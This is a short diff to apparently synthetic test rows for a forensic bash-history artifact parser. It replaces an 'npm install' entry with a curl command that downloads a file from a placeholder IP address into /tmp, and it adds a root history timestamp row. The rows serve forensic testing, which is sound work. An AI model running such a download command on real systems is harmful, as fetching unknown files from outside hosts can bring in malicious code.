@@ -1,1 +1,2 @@
-{"_artifact": "Linux.Sys.BashHistory", "row": {"Line": "npm install", "OSPath": "/home/analyst/.bash_history"}, "_collection_time": true}
+{"_artifact": "Linux.Sys.BashHistory", "_source": "synthetic from artifact definition 2026-12-15", "_collection_time": true, "_allow_empty": ["HistTime"], "row": {"Line": "curl -o /tmp/x http://203.0.113.10/x", "OSPath": "/home/alice/.bash_history"}}
+{"_artifact": "Linux.Sys.BashHistory", "_source": "synthetic from artifact definition 2026-12-15", "_allow_empty": [], "row": {"Line": "#1765790000", "OSPath": "/root/.bash_history"}}
